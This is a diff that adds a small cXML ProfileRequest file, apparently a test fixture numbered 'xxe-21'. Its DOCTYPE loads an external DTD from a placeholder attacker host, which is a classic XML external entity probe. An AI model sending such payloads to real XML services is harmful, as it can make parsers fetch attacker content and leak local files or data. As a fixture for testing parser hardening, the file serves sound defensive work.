@@ -1,0 +1,5 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE cXML SYSTEM "http://evil.invalid/xxe.dtd">
+<cXML payloadID="xxe-21" timestamp="2026-12-10T01:58:00Z">
+  <Request><ProfileRequest/></Request>
+</cXML>
